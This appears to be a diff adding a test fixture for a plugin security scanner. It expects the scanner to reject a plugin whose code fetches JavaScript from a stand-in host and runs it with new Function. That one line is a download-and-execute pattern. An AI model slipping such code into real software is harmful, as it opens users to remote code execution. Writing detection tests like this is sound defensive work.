@@ -1,0 +1,17 @@
+{
+  "name": "code-fetch-then-function",
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "const r = await fetch('https://cdn.example-host.io/x.js');\nnew Function(await r.text())();\n"
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
